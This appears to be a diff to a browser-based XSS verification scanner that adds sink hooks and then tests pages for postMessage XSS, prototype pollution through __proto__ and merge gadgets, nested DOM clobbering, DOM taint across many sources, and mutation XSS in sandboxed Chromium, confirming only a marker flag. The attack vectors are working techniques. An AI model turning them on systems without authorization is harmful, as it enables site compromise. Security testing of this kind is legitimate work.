@@ -38,6 +38,7 @@ import { mkdir, writeFile } from 'node:fs/promises';
 import { join } from 'node:path';
 import { generateMarker } from './marker.js';
 import { assessCsp, analyzeOriginValidation, sinkReachability, severityFor } from './evidence.js';
+import { domSurface, postMessageVariants, clobberCandidatesDeep, pollutionVectors, mxssFixtures } from './dom-engine.js';
 
 const SANDBOX_CHROMIUM = '/opt/hatch/bin/hatch-chromium-sandbox';
 
@@ -83,6 +84,70 @@ window.__xssEvidence = { sinkWrites: [], mutations: [], messages: [], listeners:
     }
     return origAdd(type, handler, opts);
   };
+  // Deep sink hooks: code-execution, attribute, parser, URL sinks.
+  try {
+    const origEval = window.eval;
+    window.eval = function (code) { rec('eval', code); return origEval.call(window, code); };
+    const OrigFunction = window.Function;
+    window.Function = function (...args) { rec('Function', args.join(',')); return OrigFunction(...args); };
+    window.Function.prototype = OrigFunction.prototype;
+    for (const fn of ['setTimeout', 'setInterval']) {
+      const orig = window[fn];
+      window[fn] = function (code, ...rest) {
+        if (typeof code === 'string') rec(fn + '-string', code);
+        return orig.call(window, code, ...rest);
+      };
+    }
+    const origSetAttr = Element.prototype.setAttribute;
+    Element.prototype.setAttribute = function (name, value) {
+      if (/^on/i.test(name) || /^(src|href|srcdoc|action|formaction)$/i.test(name)) {
+        rec('setAttribute:' + name, value);
+      }
+      return origSetAttr.call(this, name, value);
+    };
+    if (window.DOMParser) {
+      const origParse = DOMParser.prototype.parseFromString;
+      DOMParser.prototype.parseFromString = function (str, type) {
+        rec('DOMParser.parseFromString', str); return origParse.call(this, str, type);
+      };
+    }
+    if (window.Range && Range.prototype.createContextualFragment) {
+      const origFrag = Range.prototype.createContextualFragment;
+      Range.prototype.createContextualFragment = function (str) {
+        rec('Range.createContextualFragment', str); return origFrag.call(this, str);
+      };
+    }
+    for (const [Ctor, props] of [[window.HTMLIFrameElement, ['src', 'srcdoc']],
+      [window.HTMLImageElement, ['src']], [window.HTMLAnchorElement, ['href']],
+      [window.HTMLScriptElement, ['src']], [window.HTMLFormElement, ['action']]]) {
+      if (!Ctor) continue;
+      for (const prop of props) {
+        const desc = Object.getOwnPropertyDescriptor(Ctor.prototype, prop);
+        if (desc && desc.set) {
+          Object.defineProperty(Ctor.prototype, prop, {
+            configurable: true, enumerable: desc.enumerable, get: desc.get,
+            set(v) { rec(Ctor.name + '.' + prop, v); return desc.set.call(this, v); },
+          });
+        }
+      }
+    }
+    // jQuery sinks, hooked when the library appears.
+    let jqTries = 0;
+    const jqTimer = setInterval(() => {
+      const $ = window.jQuery || window.$;
+      if ($ && $.fn && !$.fn.__xssHooked) {
+        $.fn.__xssHooked = true;
+        for (const fn of ['html', 'append', 'prepend', 'after', 'before']) {
+          const orig = $.fn[fn];
+          if (typeof orig === 'function') $.fn[fn] = function (...args) {
+            if (args.length) rec('jQuery.' + fn, args[0]);
+            return orig.apply(this, args);
+          };
+        }
+        clearInterval(jqTimer);
+      } else if (++jqTries > 40) clearInterval(jqTimer);
+    }, 50);
+  } catch {}
   try {
     const observer = new MutationObserver((records) => {
       for (const r of records.slice(0, 20)) {
@@ -173,15 +238,7 @@ export function hoistingFixtures(identifier, marker) {
  *  bare X into a sink) — DOM-clobbering candidates. Declared const/let
  *  cannot be clobbered; named element access can shadow undeclared reads. */
 export function clobberCandidates(html = '') {
-  const names = new Set();
-  const skip = new Set(['location','document','window','navigator','history','console','event','name','length','status','top','parent','self','frames','closed','opener','origin','innerHTML','outerHTML','body','head','title','cookie','referrer','domain','URL','addEventListener','getElementById','querySelector','querySelectorAll','createElement','write','writeln']);
-  for (const m of String(html).matchAll(/(?:window|document)\.([A-Za-z_$][\w$]*)/g)) {
-    if (!skip.has(m[1])) names.add(m[1]);
-  }
-  for (const m of String(html).matchAll(/(?:innerHTML|outerHTML|insertAdjacentHTML|document\.write)\s*(?:\(|\+=|=)\s*(?:window\.|document\.)?([A-Za-z_$][\w$]*)/g)) {
-    if (!skip.has(m[1])) names.add(m[1]);
-  }
-  return [...names].slice(0, 6);
+  return [...new Set(clobberCandidatesDeep(html).map((c) => c.parts[0]))].slice(0, 6);
 }
 function markerProbe(marker) {
   return `<span data-xss-marker="${marker}">${marker}</span>`;
@@ -506,8 +563,13 @@ export class BrowserVerifier {
         }
       });
       const cspAssessment = assessCsp(plan.csp ?? null);
-      const originAnalysis = analyzeOriginValidation(plan.html ?? '');
-      const reachability = sinkReachability(plan.html ?? '');
+      const domCode = `${plan.html ?? ''}\n${plan.jsSource ?? ''}`;
+      const surface = domSurface(domCode);
+      const originAnalysis = surface.postMessage.hasListener
+        ? { ...surface.postMessage.origin, hasListener: true }
+        : analyzeOriginValidation(domCode);
+      const reachability = sinkReachability(domCode);
+      const domChains = [];
       const record = (r) => {
         r.severity = severityFor(r.category, r.classification);
         records.push(r); return r;
@@ -862,18 +924,19 @@ export class BrowserVerifier {
         try {
           // Structured fuzz variants: many handlers ignore raw strings
           // but sink e.data.html / e.data.payload / array payloads.
-          const pmVariants = [probe, { html: probe }, { data: probe },
-            { type: 'xss', payload: probe }, [probe], { message: probe }];
+          const pmSchema = surface.postMessage;
+          const pmVariantList = postMessageVariants(pmSchema, probe);
+          const pmVariants = pmVariantList.map((v) => v.value);
           attackerBody = `<html><body><iframe id="t" src="${rawUrl}"></iframe>
               <script>
                 document.getElementById('t').addEventListener('load', () => {
                   const variants = ${JSON.stringify(pmVariants)};
                   variants.forEach((v, i) => setTimeout(() =>
-                    document.getElementById('t').contentWindow.postMessage(v, '*'), 250 + i * 180));
+                    document.getElementById('t').contentWindow.postMessage(v, '*'), 200 + i * 100));
                 });
               </script></body></html>`;
           await page.goto('http://attacker.lab/', { waitUntil: 'load' }).catch(() => {});
-          await page.waitForTimeout(1700);
+          await page.waitForTimeout(350 + pmVariants.length * 110);
           const frame = page.frames().find((f) => f.url().startsWith(new URL(rawUrl).origin));
           let obs = { elementParsed: false, evidence: { sinkWrites: [], messages: [], mutations: [] } };
           if (frame) {
@@ -893,19 +956,23 @@ export class BrowserVerifier {
             : (msgHit && sinkHit) ? 'POTENTIAL' : 'FALSE POSITIVE';
           const evidence = {
             marker, probe, attackerOrigin: 'http://attacker.lab', targetUrl: rawUrl,
-            variantsSent: ['string','{html}','{data}','{type,payload}','[array]','{message}'], messagesReceived: obs.evidence.messages ?? [], sinkWrites: obs.evidence.sinkWrites ?? [],
+            variantsSent: pmVariantList.map((v) => v.label),
+            schema: { properties: pmSchema.properties, discriminators: pmSchema.discriminators,
+              expectsJson: pmSchema.expectsJson, expectsArray: pmSchema.expectsArray },
+            messagesReceived: obs.evidence.messages ?? [], sinkWrites: obs.evidence.sinkWrites ?? [],
             elementParsed: obs.elementParsed, executed: Boolean(obs.executed),
             proofType: obs.executed ? 'execution' : msgHit ? 'message-received' : 'none',
             originAnalysis, csp: cspAssessment, consoleErrors: capture.consoleErrors,
             network: capture.network.slice(0, 10),
             note: 'Attacker page fulfilled locally via request routing; no external traffic.',
           };
+          domChains.push({ source: 'postMessage', sink: sinkHit?.sink ?? null, executed: Boolean(obs.executed), variants: pmVariantList.length });
           const saved = await this.saveEvidence(`postmessage-${marker}`, evidence, page);
           record({
             category: 'POSTMESSAGE XSS', classification, parameter: 'window message', url: rawUrl,
             proofType: evidence.proofType,
             evidence: classification === 'CONFIRMED'
-              ? `Chromium cross-origin postMessage (origin http://attacker.lab) reached ${sinkHit?.sink ?? 'sink'} and executed (flag-only); origin validation: ${originAnalysis.classification}`
+              ? `Chromium cross-origin postMessage schema[${pmSchema.properties.join(',') || 'generic'}] (origin http://attacker.lab) reached ${sinkHit?.sink ?? 'sink'} and executed (flag-only); origin validation: ${originAnalysis.classification}`
               : classification === 'POTENTIAL'
                 ? `Chromium: cross-origin message received (origin validation: ${originAnalysis.classification}) but execution unproven`
                 : `Chromium: cross-origin message did not reach a sink (origin validation: ${originAnalysis.classification})`,
@@ -992,14 +1059,11 @@ export class BrowserVerifier {
       {
         const marker = generateMarker('HEMKEL_PP');
         const probe = execProbe(marker);
-        const variants = [
-          ['query __proto__', (u) => { u.searchParams.set('__proto__[xssMarker]', probe); }],
-          ['query constructor.prototype', (u) => { u.searchParams.set('constructor[prototype][xssMarker]', probe); }],
-          ['hash __proto__', (u) => { u.hash = `__proto__[xssMarker]=${encodeURIComponent(probe)}`; }],
-        ];
+        const variants = pollutionVectors(rawUrl, probe)
+          .map((v) => [v.label, v.url]);
         let best = null;
-        for (const [label, apply] of variants) {
-          const testUrl = new URL(rawUrl); apply(testUrl);
+        for (const [label, variantUrl] of variants) {
+          const testUrl = new URL(variantUrl);
           const { page } = await this.openPage(context);
           try {
             await page.goto(testUrl.href, { waitUntil: 'load' }).catch(() => {});
@@ -1023,6 +1087,45 @@ export class BrowserVerifier {
             if (state.executed) break;
           } finally { await page.close().catch(() => {}); }
         }
+        if (!best?.state.executed) {
+          // JSON body vector + in-page merge gadget (lodash/jQuery/custom):
+          // pollute through the library the page itself ships, then trigger.
+          const { page } = await this.openPage(context);
+          try {
+            await page.goto(rawUrl, { waitUntil: 'load' }).catch(() => {});
+            await page.waitForTimeout(250);
+            const state = await page.evaluate(async ({ probe, marker }) => {
+              const payload = JSON.parse(`{"__proto__":{"xssMarker":${JSON.stringify(probe)}}}`);
+              try {
+                await fetch(location.pathname, { method: 'POST',
+                  headers: { 'content-type': 'application/json' },
+                  body: JSON.stringify(payload) });
+              } catch {}
+              try { if (window._?.merge) window._.merge({}, payload); } catch {}
+              try { if (window._?.defaultsDeep) window._.defaultsDeep({}, payload); } catch {}
+              try { if (window.$?.extend) window.$.extend(true, {}, payload); } catch {}
+              try { if (typeof window.merge === 'function') window.merge({}, payload); } catch {}
+              try { if (typeof window.deepMerge === 'function') window.deepMerge({}, payload); } catch {}
+              for (const el of document.querySelectorAll('button,[role="button"]')) {
+                try { el.click(); } catch {}
+              }
+              window.dispatchEvent(new HashChangeEvent('hashchange'));
+              await new Promise((r) => setTimeout(r, 300));
+              const polluted = String(({}).xssMarker ?? '').includes(probe.slice(0, 24))
+                || String(({}).xssMarker ?? '').length > 0;
+              const executed = Array.isArray(window.__xssExec) && window.__xssExec.includes(marker);
+              const sinkHit = (window.__xssEvidence?.sinkWrites ?? []).some((w) => w.value.includes(marker));
+              try { delete Object.prototype.xssMarker; } catch {}
+              return { polluted, executed, sinkHit };
+            }, { probe, marker }).catch(() => ({ polluted: false, executed: false, sinkHit: false }));
+            if (state.executed || (state.polluted && !best?.state.polluted)) {
+              best = { label: 'json-body/merge-gadget', url: rawUrl, state };
+            }
+          } finally { await page.close().catch(() => {}); }
+        }
+        domChains.push({ source: 'prototype-pollution', sink: best?.state.sinkHit ? 'sink' : null,
+          executed: Boolean(best?.state.executed), variant: best?.label ?? null,
+          gadgets: surface.mergeGadgets });
         const classification = best?.state.executed ? 'CONFIRMED'
           : best?.state.polluted ? 'POTENTIAL' : 'FALSE POSITIVE';
         record({
@@ -1034,67 +1137,95 @@ export class BrowserVerifier {
             : classification === 'POTENTIAL'
               ? `Chromium: ${best.label} polluted Object.prototype (cleaned up) but no sink execution proven`
               : 'Chromium: Object.prototype not polluted by __proto__/constructor/hash variants',
-          detail: { marker, variant: best?.label, url: best?.url, ...best?.state }, evidenceFiles: null,
+          detail: { marker, variant: best?.label, url: best?.url, gadgets: surface.mergeGadgets, ...best?.state }, evidenceFiles: null,
         });
       }
 
-      // --- DOM Clobbering: plant named elements shadowing globals the
-      // page reads (window.X/document.X/bare X into sink), trigger the
-      // page's own handlers, CONFIRMED only on flag execution.
+      // --- DOM Clobbering (deep): nested config reads a.b.c shadowed by
+      // named elements (form/fieldset/input chains, anchor/img), then
+      // re-trigger handlers/init. CONFIRMED only on flag execution.
       {
-        const candidates = clobberCandidates(plan.html ?? '');
-        if (candidates.length) {
+        const deepCandidates = clobberCandidatesDeep(domCode);
+        if (deepCandidates.length) {
           const marker = generateMarker('HEMKEL_CLOBBER');
           const probe = execProbe(marker);
           const { page } = await this.openPage(context);
           try {
             await page.goto(rawUrl, { waitUntil: 'load' }).catch(() => {});
             await page.waitForTimeout(200);
-            const kinds = Object.fromEntries(candidates.map((n) => [n,
-              new RegExp(`document\\.${n}\\b`).test(plan.html ?? '') ? 'form' : 'anchor']));
-            const planted = await page.evaluate(({ names, probe, kinds }) => {
+            const planted = await page.evaluate(({ candidates, probe }) => {
               const done = [];
-              for (const name of names) {
+              const seenFirst = new Set();
+              const mkInput = (name) => {
+                const input = document.createElement('input');
+                input.name = name; input.value = probe; return input;
+              };
+              // Deepest candidate per first name wins: duplicate id/name
+              // elements turn named access into an HTMLCollection and
+              // break the chain (document.app.settings -> undefined).
+              const byFirst = new Map();
+              for (const cand of candidates) {
+                const prev = byFirst.get(cand.parts[0]);
+                if (!prev || cand.parts.length > prev.parts.length) byFirst.set(cand.parts[0], cand);
+              }
+              for (const cand of byFirst.values()) {
                 try {
-                  if (kinds[name] === 'anchor') {
-                    const a = document.createElement('a');
-                    a.id = name; a.href = probe; document.body.appendChild(a);
-                    done.push(name); continue;
-                  }
+                  const [first, ...rest] = cand.parts;
+                  if (seenFirst.has(first)) continue;
+                  seenFirst.add(first);
                   const form = document.createElement('form');
-                  form.id = name; form.name = name;
-                  for (const prop of ['html', 'value', 'url', 'src', 'href', 'content']) {
-                    const input = document.createElement('input');
-                    input.name = prop; input.value = probe; form.appendChild(input);
+                  form.id = first; form.name = first;
+                  const inputNames = new Set(['html', 'value', 'url', 'src', 'href', 'content', 'template']);
+                  // a.b.value: input[name=b] is the chain (fieldset
+                  // named access does not expose its controls in Chrome).
+                  if (rest.length === 1 || (rest.length === 2 && rest[1] === 'value')) {
+                    inputNames.add(rest[0]);
+                  }
+                  for (const prop of inputNames) form.appendChild(mkInput(prop));
+                  if (rest.length >= 3 || (rest.length === 2 && rest[1] !== 'value')) {
+                    const fieldset = document.createElement('fieldset');
+                    fieldset.name = rest[0];
+                    const inner = new Set([rest[1], 'html', 'value', 'content', 'template']);
+                    for (const prop of inner) fieldset.appendChild(mkInput(prop));
+                    form.appendChild(fieldset);
                   }
                   document.body.appendChild(form);
-                  done.push(name);
+                  done.push(cand.path);
                 } catch {}
               }
               return done;
-            }, { names: candidates, probe, kinds }).catch(() => []);
+                        }, { candidates: deepCandidates, probe }).catch(() => []);
             await page.evaluate(() => {
               for (const el of document.querySelectorAll('button,[role="button"]')) {
                 try { el.click(); } catch {}
               }
+              for (const fn of ['init', 'render', 'main', 'start', 'boot']) {
+                try { if (typeof window[fn] === 'function') window[fn](); } catch {}
+              }
               window.dispatchEvent(new HashChangeEvent('hashchange'));
+              window.dispatchEvent(new PopStateEvent('popstate'));
+              document.dispatchEvent(new Event('DOMContentLoaded'));
             }).catch(() => {});
             await page.waitForTimeout(300);
             const obs = await observePage(page, marker).catch(() => ({ executed: false }));
+            const sinkHit = obs.evidence?.sinkWrites?.find((w) => w.value.includes(marker));
+            domChains.push({ source: 'dom-clobbering', sink: sinkHit?.sink ?? null,
+              executed: Boolean(obs.executed), candidates: deepCandidates.map((c) => c.path) });
             const classification = obs.executed ? 'CONFIRMED' : 'POTENTIAL';
             record({
               category: 'DOM CLOBBERING', classification,
-              parameter: `named-access:${candidates.join(',')}`, url: rawUrl,
+              parameter: `named-access:${deepCandidates.map((c) => c.path).join(',')}`, url: rawUrl,
               proofType: obs.executed ? 'execution' : 'clobberable-read',
               evidence: obs.executed
-                ? `Chromium: clobbered global(s) [${planted.join(', ')}] via id/name named access reached sink, flag executed`
-                : `Chromium: page reads clobberable global(s) [${candidates.join(', ')}]; planted named elements, sink execution unproven`,
-              detail: { marker, candidates, planted, executed: Boolean(obs.executed) },
+                ? `Chromium: clobbered nested read(s) [${planted.join(', ')}] via named access reached sink, flag executed`
+                : `Chromium: page reads clobberable global/config [${deepCandidates.map((c) => c.path).join(', ')}]; planted named elements, sink execution unproven`,
+              detail: { marker, candidates: deepCandidates, planted, executed: Boolean(obs.executed) },
               evidenceFiles: null,
             });
           } finally { await page.close().catch(() => {}); }
         }
       }
+
 
       // --- DOM input-fill: inject EVERY input column on the page (all
       // frames, all text-like types, textarea, select, contenteditable),
@@ -1230,9 +1361,197 @@ export class BrowserVerifier {
         }
       }
 
+      // --- Runtime DOM taint: unique marker per source, planted where
+      // that source actually lives, sink hooks observe the exact
+      // source->sink chain. CONFIRMED only on flag execution.
+      if (plan.domEngine !== false) {
+        const detected = new Set(surface.sources);
+        const paramNames = [...new Set((plan.getParams ?? []).map((x) => x.name))].slice(0, 3);
+        const storageKeys = [...new Set([...(surface.storageKeys ?? []),
+          'xssDom', 'html', 'content', 'name', 'q', 'search'])].slice(0, 8);
+        const taintRuns = [];
+        const runTaint = async (source, setup) => {
+          const marker = generateMarker('HEMKEL_TAINT');
+          const probe = execProbe(marker);
+          const { page } = await this.openPage(context);
+          try {
+            await setup(page, probe, marker);
+            await page.waitForTimeout(300);
+            await page.evaluate(() => {
+              for (const el of document.querySelectorAll('button,[role="button"]')) {
+                try { el.click(); } catch {}
+              }
+              window.dispatchEvent(new HashChangeEvent('hashchange'));
+              window.dispatchEvent(new PopStateEvent('popstate'));
+            }).catch(() => {});
+            await page.waitForTimeout(250);
+            const obs = await observePage(page, marker).catch(() => ({ executed: false, evidence: { sinkWrites: [] } }));
+            const sinkHit = obs.evidence?.sinkWrites?.find((w) => w.value.includes(marker));
+            const chain = { source, sink: sinkHit?.sink ?? null,
+              executed: Boolean(obs.executed), sinkReached: Boolean(sinkHit),
+              elementParsed: Boolean(obs.elementParsed) };
+            taintRuns.push(chain); domChains.push(chain);
+            return chain;
+          } catch {
+            const chain = { source, sink: null, executed: false, sinkReached: false, error: true };
+            taintRuns.push(chain); domChains.push(chain);
+            return chain;
+          } finally { await page.close().catch(() => {}); }
+        };
+        await runTaint('location.hash', async (page, probe) => {
+          const u = new URL(rawUrl); u.hash = encodeURIComponent(probe);
+          await page.goto(u.href, { waitUntil: 'load' }).catch(() => {});
+        });
+        for (const name of (paramNames.length ? paramNames : ['q'])) {
+          await runTaint(`location.search:${name}`, async (page, probe) => {
+            const u = new URL(rawUrl); u.searchParams.set(name, probe);
+            await page.goto(u.href, { waitUntil: 'load' }).catch(() => {});
+          });
+        }
+        if (detected.has('location.pathname') || detected.has('location.href') || detected.has('document.URL')) {
+          await runTaint('location.pathname', async (page, probe) => {
+            const u = new URL(rawUrl);
+            u.pathname = `${u.pathname.replace(/\/$/, '')}/${encodeURIComponent(probe)}`;
+            await page.goto(u.href, { waitUntil: 'load' }).catch(() => {});
+          });
+        }
+        if (detected.has('window.name')) {
+          await runTaint('window.name', async (page, probe) => {
+            await page.goto(rawUrl, { waitUntil: 'load' }).catch(() => {});
+            await page.evaluate((v) => { window.name = v; }, probe).catch(() => {});
+            await page.goto(rawUrl, { waitUntil: 'load' }).catch(() => {});
+          });
+        }
+        for (const [source, store] of [['localStorage', 'localStorage'], ['sessionStorage', 'sessionStorage']]) {
+          if (!detected.has(source)) continue;
+          await runTaint(source, async (page, probe) => {
+            await page.goto(rawUrl, { waitUntil: 'load' }).catch(() => {});
+            await page.evaluate(({ store, keys, probe }) => {
+              for (const k of keys) { try { window[store].setItem(k, probe); } catch {} }
+            }, { store, keys: storageKeys, probe }).catch(() => {});
+            await page.goto(rawUrl, { waitUntil: 'load' }).catch(() => {});
+          });
+        }
+        if (detected.has('document.cookie')) {
+          await runTaint('document.cookie', async (page, probe) => {
+            await page.goto(rawUrl, { waitUntil: 'load' }).catch(() => {});
+            await page.evaluate((v) => {
+              document.cookie = `xssDom=${encodeURIComponent(v)}; path=/`;
+              document.cookie = `html=${encodeURIComponent(v)}; path=/`;
+            }, probe).catch(() => {});
+            await page.goto(rawUrl, { waitUntil: 'load' }).catch(() => {});
+            await page.evaluate(() => {
+              document.cookie = 'xssDom=; path=/; max-age=0';
+              document.cookie = 'html=; path=/; max-age=0';
+            }).catch(() => {});
+          });
+        }
+        if (detected.has('history.state')) {
+          await runTaint('history.state', async (page, probe) => {
+            await page.goto(rawUrl, { waitUntil: 'load' }).catch(() => {});
+            await page.evaluate((v) => {
+              history.pushState({ html: v, content: v, data: v }, '', location.href);
+              window.dispatchEvent(new PopStateEvent('popstate', { state: history.state }));
+            }, probe).catch(() => {});
+          });
+        }
+        if (detected.has('document.referrer') || detected.has('document.URL')) {
+          await runTaint('document.referrer', async (page, probe) => {
+            attackerBody = `<html><body><a id="go" href="${rawUrl}">go</a></body></html>`;
+            await page.goto(`http://attacker.lab/${encodeURIComponent(probe)}`,
+              { waitUntil: 'load' }).catch(() => {});
+            await page.evaluate(() => document.getElementById('go')?.click()).catch(() => {});
+            await page.waitForTimeout(400);
+          });
+        }
+        const confirmedChain = taintRuns.find((c) => c.executed);
+        const sinkChain = taintRuns.find((c) => c.sinkReached);
+        record({
+          category: 'DOM XSS',
+          classification: confirmedChain ? 'CONFIRMED' : sinkChain ? 'POTENTIAL' : 'FALSE POSITIVE',
+          parameter: 'dom-taint', url: rawUrl,
+          proofType: confirmedChain ? 'execution' : sinkChain ? 'sink' : 'none',
+          evidence: confirmedChain
+            ? `Chromium DOM taint chain CONFIRMED: ${confirmedChain.source} -> ${confirmedChain.sink ?? 'sink'} executed flag (per-source unique marker)`
+            : sinkChain
+              ? `Chromium DOM taint: ${sinkChain.source} reached ${sinkChain.sink} but execution unproven (sanitizer/CSP may hold)`
+              : `Chromium DOM taint: ${taintRuns.length} source(s) planted (${taintRuns.map((c) => c.source).join(', ')}), none reached a sink`,
+          detail: { chains: taintRuns, sourcesDetected: surface.sources, sinksDetected: surface.sinks },
+          evidenceFiles: null,
+        });
+      }
+
+      // --- mXSS: namespace-confusion fixtures through the page's own
+      // sanitizer/render path (param or fragment), execution only.
+      if (plan.domEngine !== false
+        && (surface.sanitizers.length || surface.frameworks.length)) {
+        const marker = generateMarker('HEMKEL_MXSS');
+        let best = null;
+        for (const fixture of mxssFixtures(marker)) {
+          const param = (plan.getParams ?? [])[0];
+          const u = param ? urlWithParam(rawUrl, param, fixture.probe) : new URL(rawUrl);
+          if (!param) u.hash = encodeURIComponent(fixture.probe);
+          const { page } = await this.openPage(context);
+          try {
+            await page.goto(u.href, { waitUntil: 'load' }).catch(() => {});
+            await page.waitForTimeout(250);
+            const obs = await observePage(page, marker).catch(() => ({ executed: false, elementParsed: false, evidence: { sinkWrites: [] } }));
+            const sinkHit = obs.evidence?.sinkWrites?.find((w) => w.value.includes(marker));
+            const rank = obs.executed ? 3 : sinkHit ? 2 : obs.elementParsed ? 1 : 0;
+            if (!best || rank > best.rank) best = { rank, fixture, obs, sinkHit, url: u.href };
+            if (obs.executed) break;
+          } finally { await page.close().catch(() => {}); }
+        }
+        if (best) {
+          domChains.push({ source: 'mxss-fixture', sink: best.sinkHit?.sink ?? null,
+            executed: Boolean(best.obs.executed), variant: best.fixture.context });
+          record({
+            category: 'MUTATION XSS',
+            classification: best.obs.executed ? 'CONFIRMED' : best.sinkHit ? 'POTENTIAL' : 'FALSE POSITIVE',
+            parameter: (plan.getParams ?? [])[0] ? paramLabel(plan.getParams[0]) : 'fragment',
+            url: rawUrl,
+            proofType: best.obs.executed ? 'execution' : best.sinkHit ? 'sink' : 'none',
+            evidence: best.obs.executed
+              ? `Chromium mXSS ${best.fixture.context} survived sanitizer [${surface.sanitizers.map((s) => s.name).join(', ') || 'framework'}] reparse and executed flag`
+              : best.sinkHit
+                ? `Chromium mXSS ${best.fixture.context} reached ${best.sinkHit.sink} after sanitizer, execution unproven`
+                : `Chromium mXSS: ${mxssFixtures(marker).length} namespace fixtures did not execute (sanitizer held)`,
+            detail: { marker, variant: best.fixture.context, url: best.url,
+              sanitizers: surface.sanitizers, frameworks: surface.frameworks },
+            evidenceFiles: null,
+          });
+        }
+      }
+
+      // --- DOM COVERAGE: what the DOM engine saw and proved.
+      const domCoverage = {
+        sources: surface.sources, sinks: surface.sinks,
+        sanitizers: surface.sanitizers, frameworks: surface.frameworks,
+        mergeGadgets: surface.mergeGadgets,
+        postMessage: { properties: surface.postMessage.properties,
+          discriminators: surface.postMessage.discriminators,
+          origin: surface.postMessage.origin.classification },
+        clobberCandidates: surface.clobberCandidates,
+        chainsTested: domChains.length,
+        chainsConfirmed: domChains.filter((c) => c.executed).length,
+        chains: domChains,
+      };
+      records.domCoverage = domCoverage;
+      record({
+        category: 'DOM COVERAGE', classification: 'INFO',
+        parameter: 'dom-engine', url: rawUrl, proofType: 'observation',
+        evidence: `sources=[${surface.sources.join(', ') || 'none'}] sinks=[${surface.sinks.join(', ') || 'none'}] `
+          + `sanitizers=[${surface.sanitizers.map((s) => s.name + (s.risky ? '(risky-config)' : '')).join(', ') || 'none'}] `
+          + `frameworks=[${surface.frameworks.map((f) => `${f.name}:${f.sink}`).join(', ') || 'none'}] `
+          + `mergeGadgets=[${surface.mergeGadgets.join(', ') || 'none'}] `
+          + `postMessageSchema=[${surface.postMessage.properties.join(', ') || 'none'}] origin=${surface.postMessage.origin.classification} `
+          + `chains tested=${domCoverage.chainsTested} confirmed=${domCoverage.chainsConfirmed}`,
+        detail: domCoverage, evidenceFiles: null,
+      });
+
       return {
         available: true, engine: 'playwright-chromium', version: this.version,
-        headless: this.headless, records,
+        headless: this.headless, records, domCoverage: records.domCoverage ?? null,
         summary: {
           CONFIRMED: records.filter((r) => r.classification === 'CONFIRMED').length,
           POTENTIAL: records.filter((r) => r.classification === 'POTENTIAL').length,
